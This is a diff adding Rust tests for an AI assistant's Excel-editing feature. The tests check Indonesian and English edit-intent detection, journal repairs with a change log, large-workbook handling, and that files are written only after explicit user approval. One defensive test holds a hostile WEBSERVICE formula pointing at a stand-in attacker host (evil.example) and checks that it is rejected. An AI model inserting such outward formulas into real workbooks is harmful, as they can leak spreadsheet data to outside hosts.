@@ -1,9 +1,18 @@
-use super::assistant_excel::{Target, apply, finish, mentioned_name, parse, wants_edit};
+use sha2::{Digest, Sha256};
+use super::assistant_excel::{
+    MOST_OPERATIONS, Target, WORKBOOK_CHARS, accept, apply, audit_journal_plan, finish,
+    mentioned_name, parse, planner_batches, planner_input, prepare_proposal, propose, reject,
+    wants_edit,
+};
+
+static TEST_SEQ: std::sync::atomic::AtomicU64 = std::sync::atomic::AtomicU64::new(0);
 
 fn workbook() -> (std::path::PathBuf, Target) {
+    let seq = TEST_SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
     let dir = std::env::temp_dir().join(format!(
-        "vestra-excel-test-{}-{}",
+        "vestra-excel-test-{}-{}-{}",
         std::process::id(),
+        seq,
         std::time::SystemTime::now()
             .duration_since(std::time::UNIX_EPOCH)
             .unwrap()
@@ -99,7 +108,7 @@ fn finish_reports_the_copy_and_preserves_the_original_notice() {
     let text = finish(&target, answer).unwrap();
     assert!(text.contains("Analisa QA ditambahkan."));
     assert!(text.contains("Updated Excel copy") || text.contains("Salinan Excel"));
-    assert!(text.contains("_vestra.xlsx"));
+    assert!(text.contains("_fixed.xlsx"));
     std::fs::remove_dir_all(dir).ok();
 }
 
@@ -134,4 +143,365 @@ fn a_formula_stays_inside_the_workbook() {
         }
         std::fs::remove_dir_all(dir).unwrap();
     }
+}
+
+fn sha256_file(path: &std::path::Path) -> String {
+    let bytes = std::fs::read(path).unwrap();
+    format!("{:x}", Sha256::digest(&bytes))
+}
+
+fn temp_dir(label: &str) -> std::path::PathBuf {
+    let seq = TEST_SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+    let dir = std::env::temp_dir().join(format!(
+        "vestra-excel-{label}-{}-{}-{}",
+        std::process::id(),
+        seq,
+        std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap()
+            .as_nanos()
+    ));
+    std::fs::create_dir_all(&dir).unwrap();
+    dir
+}
+
+#[test]
+fn wants_edit_recognizes_m1_6_verbs_and_rejects_advisory_or_negated() {
+    for prompt in [
+        "benerin file excel ini",
+        "perbaiki jurnal kas ini",
+        "koreksi angka di sheet 1",
+        "betulkan totalnya",
+        "rapikan tabel excel",
+        "fix this excel file",
+        "clean the spreadsheet",
+        "audit jurnal kas ini",
+    ] {
+        assert!(wants_edit(prompt, true), "should detect edit: {prompt}");
+        assert!(!wants_edit(prompt, false), "must require target: {prompt}");
+    }
+    for advisory in [
+        "apa yang perlu diperbaiki di excelnya?",
+        "apakah file ini perlu dibenerin?",
+        "jangan benerin, kasih saran aja",
+        "benerin contoh fiktif aja",
+        "tolong jelaskan cara fix excel ini?",
+        "benerin file excel ini?",
+        "prefix angka dengan Rp",
+    ] {
+        assert!(!wants_edit(advisory, true), "should NOT detect edit: {advisory}");
+    }
+}
+
+#[test]
+fn finance_jurnal_kas_error_fixture_fixes_all_four_errors_with_engine_and_changelog() {
+    let dir = temp_dir("jurnal");
+    let fixture = std::path::Path::new(env!("CARGO_MANIFEST_DIR"))
+        .join("src/pages/fixtures/finance_jurnal_kas_error.xlsx");
+    let src = dir.join("finance_jurnal_kas_error.xlsx");
+    std::fs::copy(&fixture, &src).unwrap();
+    let orig_hash = sha256_file(&src);
+
+    let target = Target {
+        name: "finance_jurnal_kas_error.xlsx".into(),
+        path: src.clone(),
+    };
+    assert!(wants_edit("benerin file excel ini", true));
+
+    let plan = audit_journal_plan(&target).unwrap();
+    let mut pending = propose(&target, &plan).unwrap();
+
+    // AC6: No output file written to destination folder before Accept.
+    let entries_before: Vec<_> = std::fs::read_dir(&dir)
+        .unwrap()
+        .map(|e| e.unwrap().file_name().to_string_lossy().into_owned())
+        .collect();
+    assert_eq!(entries_before, vec!["finance_jurnal_kas_error.xlsx"]);
+
+    // Engine-verified golden numbers (hand-computed from fixture after removing duplicate row 5,
+    // normalizing F7 "Rp 28.000.000" -> 28_000_000, swapping Biaya Listrik 3_500_000 to Kredit):
+    // Debit  = 150_000_000 + 45_000_000 + 32_000_000 + 27_500_000 = 254_500_000
+    // Kredit = 12_500_000 + 28_000_000 + 3_500_000 + 15_000_000 = 59_000_000
+    // Saldo  = 254_500_000 - 59_000_000 = 195_500_000
+    let totals = pending.verified_totals.as_ref().expect("calc_engine reconciliation");
+    assert_eq!(totals.debit, 254_500_000);
+    assert_eq!(totals.credit, 59_000_000);
+    assert_eq!(totals.balance, 195_500_000);
+
+    let out = accept(&dir, &mut pending).unwrap();
+    assert!(out.file_name().unwrap().to_string_lossy().ends_with("_fixed.xlsx"));
+    assert!(out.exists());
+    assert_eq!(sha256_file(&src), orig_hash, "original file must remain untouched");
+
+    // Reopen saved copy and verify all 4 error classes fixed 100%.
+    let book = umya_spreadsheet::reader::xlsx::read(&out).unwrap();
+    let sheet = book.sheet_by_name("Jurnal_Kas_Q4_2026").unwrap();
+
+    // 1. Duplicate row deleted: only 1 occurrence of INV-2026-102, Total is now on Row 10.
+    let inv102_count = (2..=sheet.highest_row())
+        .filter(|r| sheet.value((4, *r)).contains("INV-2026-102"))
+        .count();
+    assert_eq!(inv102_count, 1, "duplicate row must be removed");
+    assert_eq!(sheet.value("C10"), "TOTAL");
+
+    // 2. Text-as-number normalized: Gaji Karyawan Oktober (now Row 6) Kredit F6 == 28000000 numeric.
+    let gaji = sheet.cell("F6").unwrap();
+    assert_eq!(gaji.value_number(), Some(28_000_000.0));
+
+    // 3. Swapped Debit/Kredit fixed: Biaya Listrik & Air (now Row 7) E7 == 0, F7 == 3500000.
+    assert_eq!(sheet.cell("E7").unwrap().value_number(), Some(0.0));
+    assert_eq!(sheet.cell("F7").unwrap().value_number(), Some(3_500_000.0));
+
+    // 4. Hardcoded totals replaced with active Excel formulas.
+    let e10 = sheet.cell("E10").unwrap();
+    let f10 = sheet.cell("F10").unwrap();
+    let g10 = sheet.cell("G10").unwrap();
+    assert!(e10.is_formula() && e10.formula().eq_ignore_ascii_case("SUM(E2:E9)"), "E10: {:?}", e10.formula());
+    assert!(f10.is_formula() && f10.formula().eq_ignore_ascii_case("SUM(F2:F9)"), "F10: {:?}", f10.formula());
+    assert!(g10.is_formula() && g10.formula().eq_ignore_ascii_case("E10-F10"), "G10: {:?}", g10.formula());
+
+    // 5. Change Log sheet present with all required columns and all 4 repair kinds.
+    let log = book.sheet_by_name("Change Log").expect("Change Log sheet required");
+    assert_eq!(log.value("A1"), "Sheet Asal");
+    assert_eq!(log.value("B1"), "Baris/Sel");
+    assert_eq!(log.value("C1"), "Nilai Lama");
+    assert_eq!(log.value("D1"), "Nilai Baru");
+    assert_eq!(log.value("E1"), "Jenis Perbaikan");
+    assert_eq!(log.value("F1"), "Alasan");
+    let kinds: Vec<String> = (2..=log.highest_row())
+        .map(|r| log.value((5, r)))
+        .collect();
+    for required in [
+        "delete_duplicate",
+        "normalize_number",
+        "swap_debit_credit",
+        "replace_hardcoded_total",
+    ] {
+        assert!(kinds.iter().any(|k| k == required), "missing kind {required} in {kinds:?}");
+    }
+
+    // 6. Verify raw OOXML forces recalculation on load and clears stale formula caches.
+    let mut zip = zip::ZipArchive::new(std::fs::File::open(&out).unwrap()).unwrap();
+    let mut wb_xml = String::new();
+    std::io::Read::read_to_string(&mut zip.by_name("xl/workbook.xml").unwrap(), &mut wb_xml).unwrap();
+    assert!(wb_xml.contains(r#"fullCalcOnLoad="1""#), "workbook.xml must force fullCalcOnLoad");
+
+    std::fs::remove_dir_all(dir).ok();
+}
+
+#[test]
+fn large_workbook_over_500_rows_100_ops_and_24k_chars_succeeds_without_truncation() {
+    assert!(MOST_OPERATIONS >= 500, "MOST_OPERATIONS must be raised well past 80");
+    assert!(WORKBOOK_CHARS >= 100_000, "WORKBOOK_CHARS must be raised well past 24k");
+
+    let dir = temp_dir("large");
+    let path = dir.join("large_ledger.xlsx");
+    let mut book = umya_spreadsheet::new_file();
+    let sheet = book.active_sheet_mut();
+    sheet.set_name("Ledger");
+    sheet.cell_mut("A1").set_value_string("Kode");
+    sheet.cell_mut("B1").set_value_string("Keterangan");
+    sheet.cell_mut("C1").set_value_string("Nilai");
+    for r in 2..=520u32 {
+        sheet.cell_mut((1, r)).set_value_string(format!("TX-{r:04}"));
+        sheet.cell_mut((2, r)).set_value_string(format!("Transaksi Operasional Harian Nomor {r:04} Deskripsi Panjang"));
+        sheet.cell_mut((3, r)).set_value_number(f64::from(r) * 100.0);
+    }
+    umya_spreadsheet::writer::xlsx::write(&book, &path).unwrap();
+    let target = Target { name: "large_ledger.xlsx".into(), path: path.clone() };
+
+    // planner_input must not silently truncate past 24k chars.
+    let extract = planner_input(&target, "perbaiki 120 baris").unwrap();
+    assert!(extract.chars().count() > 24_000, "extract should exceed 24k chars");
+    assert!(extract.contains("Row 520	TX-0520"), "row 520 must not be truncated");
+
+    // planner_batches paginates cleanly without losing rows.
+    let batches = planner_batches(&target, "perbaiki", 10_000).unwrap();
+    assert!(batches.len() >= 3, "should split into multiple batches");
+    assert!(batches.last().unwrap().contains("Row 520	TX-0520"));
+
+    // 120 edit operations (> old 80 limit) must parse, propose, and accept cleanly.
+    let ops: Vec<serde_json::Value> = (2..=121u32)
+        .map(|r| serde_json::json!({
+            "type": "set_cell",
+            "sheet": "Ledger",
+            "cell": format!("C{r}"),
+            "value": f64::from(r) * 200.0,
+            "reason": "Koreksi tarif"
+        }))
+        .collect();
+    let plan_json = serde_json::json!({
+        "summary": "Koreksi 120 baris",
+        "operations": ops,
+    })
+    .to_string();
+    let plan = parse(&plan_json).unwrap();
+    let mut pending = propose(&target, &plan).unwrap();
+    assert_eq!(pending.changes.len(), 120);
+    let out = accept(&dir, &mut pending).unwrap();
+
+    let edited = umya_spreadsheet::reader::xlsx::read(&out).unwrap();
+    let ledger = edited.sheet_by_name("Ledger").unwrap();
+    assert_eq!(ledger.cell("C2").unwrap().value_number(), Some(400.0));
+    assert_eq!(ledger.cell("C121").unwrap().value_number(), Some(24_200.0));
+    assert_eq!(ledger.value("A520"), "TX-0520");
+    let log = edited.sheet_by_name("Change Log").unwrap();
+    assert_eq!(log.highest_row(), 121); // 1 header + 120 changes
+
+    std::fs::remove_dir_all(dir).ok();
+}
+
+#[test]
+fn round_trip_single_cell_edit_preserves_untouched_cells_formulas_and_styles() {
+    let dir = temp_dir("roundtrip");
+    let path = dir.join("styled.xlsx");
+    let mut book = umya_spreadsheet::new_file();
+    let s1 = book.active_sheet_mut();
+    s1.set_name("Ringkasan");
+    s1.cell_mut("A1").set_value_string("Akun");
+    s1.style_mut("A1").font_mut().set_bold(true);
+    s1.cell_mut("B1").set_value_string("Nilai");
+    s1.cell_mut("A2").set_value_string("Kas");
+    s1.cell_mut("B2").set_value_number(10);
+    s1.cell_mut("A3").set_value_string("Bank");
+    s1.cell_mut("B3").set_value_number(20);
+    s1.cell_mut("A4").set_value_string("Total");
+    s1.cell_mut("B4").set_formula("SUM(B2:B3)");
+    let s2 = book.new_sheet("Catatan").unwrap();
+    s2.cell_mut("A1").set_value_string("Tetap utuh");
+    umya_spreadsheet::writer::xlsx::write(&book, &path).unwrap();
+    let orig_hash = sha256_file(&path);
+
+    let target = Target { name: "styled.xlsx".into(), path: path.clone() };
+    let plan = parse(r#"{"summary":"Ubah B2","operations":[{"type":"set_cell","sheet":"Ringkasan","cell":"B2","value":99,"reason":"Update kas"}]}"#).unwrap();
+    let mut pending = propose(&target, &plan).unwrap();
+    let out = accept(&dir, &mut pending).unwrap();
+
+    assert_eq!(sha256_file(&path), orig_hash);
+    let edited = umya_spreadsheet::reader::xlsx::read(&out).unwrap();
+    let r = edited.sheet_by_name("Ringkasan").unwrap();
+    assert_eq!(r.cell("B2").unwrap().value_number(), Some(99.0));
+    assert_eq!(r.value("A1"), "Akun");
+    assert_eq!(r.value("A2"), "Kas");
+    assert_eq!(r.cell("B3").unwrap().value_number(), Some(20.0));
+    assert!(r.cell("B4").unwrap().is_formula());
+    assert_eq!(r.cell("B4").unwrap().formula(), "SUM(B2:B3)");
+    assert!(r.style("A1").font().is_some_and(|f| f.bold()));
+    assert_eq!(edited.sheet_by_name("Catatan").unwrap().value("A1"), "Tetap utuh");
+
+    let log = edited.sheet_by_name("Change Log").unwrap();
+    assert_eq!(log.value("A2"), "Ringkasan");
+    assert_eq!(log.value("B2"), "B2");
+    assert_eq!(log.value("C2"), "10");
+    assert_eq!(log.value("D2"), "99");
+
+    std::fs::remove_dir_all(dir).ok();
+}
+
+#[test]
+fn accept_consumes_pending_and_reject_blocks_saving() {
+    let (dir, target) = workbook();
+    let plan = parse(r#"{"summary":"Edit","operations":[{"type":"set_cell","sheet":"Data","cell":"B2","value":10}]}"#).unwrap();
+
+    // Propose writes nothing.
+    let mut pending = propose(&target, &plan).unwrap();
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 1);
+
+    // First accept succeeds and writes input_fixed.xlsx.
+    let first = accept(&dir, &mut pending).unwrap();
+    assert!(first.exists());
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 2);
+
+    // Second accept on same Pending MUST fail and write nothing (no "(2).xlsx" or "_2.xlsx").
+    assert!(accept(&dir, &mut pending).is_err());
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 2);
+
+    // Reject blocks any subsequent accept.
+    let mut pending2 = propose(&target, &plan).unwrap();
+    reject(&mut pending2);
+    assert!(pending2.rejected);
+    assert!(accept(&dir, &mut pending2).is_err());
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 2);
+
+    std::fs::remove_dir_all(dir).ok();
+}
+
+#[test]
+fn delete_row_and_outward_total_formula_are_handled_safely() {
+    let dir = temp_dir("ops");
+    let path = dir.join("ops.xlsx");
+    let mut book = umya_spreadsheet::new_file();
+    let s = book.active_sheet_mut();
+    s.set_name("Data");
+    s.cell_mut("A1").set_value_string("Nama");
+    s.cell_mut("B1").set_value_string("Nilai");
+    s.cell_mut("A2").set_value_string("Satu");
+    s.cell_mut("B2").set_value_number(10);
+    s.cell_mut("A3").set_value_string("HapusAku");
+    s.cell_mut("B3").set_value_number(999);
+    s.cell_mut("A4").set_value_string("Dua");
+    s.cell_mut("B4").set_value_number(20);
+    umya_spreadsheet::writer::xlsx::write(&book, &path).unwrap();
+
+    let target = Target { name: "ops.xlsx".into(), path };
+    let plan = parse(r#"{"summary":"Hapus baris 3","operations":[{"type":"delete_row","sheet":"Data","row":3,"reason":"Baris salah"}]}"#).unwrap();
+    let mut pending = propose(&target, &plan).unwrap();
+    let out = accept(&dir, &mut pending).unwrap();
+    let edited = umya_spreadsheet::reader::xlsx::read(&out).unwrap();
+    let data = edited.sheet_by_name("Data").unwrap();
+    assert_eq!(data.value("A2"), "Satu");
+    assert_eq!(data.value("A3"), "Dua");
+    assert_eq!(data.cell("B3").unwrap().value_number(), Some(20.0));
+
+    // Outward formula in replace_hardcoded_total must be rejected.
+    let bad_json = serde_json::json!({"summary":"Bad","operations":[{"type":"replace_hardcoded_total","sheet":"Data","cell":"B4","formula":"=WEBSERVICE(\"https://evil.example\")"}]}).to_string();
+    let bad = parse(&bad_json).unwrap();
+    assert!(propose(&target, &bad).is_err());
+
+    std::fs::remove_dir_all(dir).ok();
+}
+
+#[test]
+fn excel_workspace_write_goes_through_358_authorization_path() {
+    let (dir, target) = workbook();
+    let answer = r#"{"summary":"Koreksi qty","operations":[{"type":"set_cell","sheet":"Data","cell":"B2","value":42}]}"#;
+    let (diff, order) = prepare_proposal(&target, answer).unwrap();
+    assert!(diff.contains("B2"));
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 1, "prepare_proposal must not write to disk");
+
+    let _lock = super::migration_gate_tests::ENV.lock().unwrap();
+    let _ws = super::migration_gate_tests::fixture_workspace();
+    let mut app = super::migration_gate_tests::start();
+    app.chat.current = Some(1);
+    app.chat.thread.push((true, "benerin file excel ini".into()));
+    app.chat.thread.push((false, diff));
+    let turn = 1;
+
+    // 1. Advisory prompt must block Order::EditExcel (0 files written).
+    super::bot_do::model_orders(&mut app, turn, vec![order.clone()], Some("jangan benerin, kasih saran aja"), true);
+    assert!(matches!(app.chat.deeds.last().unwrap().state, super::bot_do::State::Failed(_)));
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 1);
+
+    // 2. Imperative prompt holds Order::EditExcel as Kind::Proposed (Waiting), still 0 files written.
+    app.chat.deeds.clear();
+    super::bot_do::model_orders(&mut app, turn, vec![order], Some("benerin file excel ini"), true);
+    assert_eq!(app.chat.deeds.len(), 1);
+    assert_eq!(app.chat.deeds[0].state, super::bot_do::State::Waiting);
+    assert!(matches!(app.chat.deeds[0].kind, super::bot_do::Kind::Proposed(..)));
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 1, "must wait for explicit user Approve");
+
+    // 3. Explicit user Approve via #358 proposal_decision writes the _fixed.xlsx copy ONCE.
+    super::assistant::save_chats(&mut app);
+    let expected = app.chat.deeds[0].kind.clone();
+    let chat = app.chat.current;
+    let bot = app.bot_ui.active;
+    super::bot_do::proposal_decision(&mut app, turn, 0, chat, bot, &expected, true);
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 2, "Approve must write one _fixed.xlsx copy");
+    assert!(dir.join("input_fixed.xlsx").exists());
+
+    // 4. Second Approve on the same proposal is a no-op (writes nothing).
+    super::bot_do::proposal_decision(&mut app, turn, 0, chat, bot, &expected, true);
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 2, "second Approve must not write another file");
+
+    std::fs::remove_dir_all(dir).ok();
 }
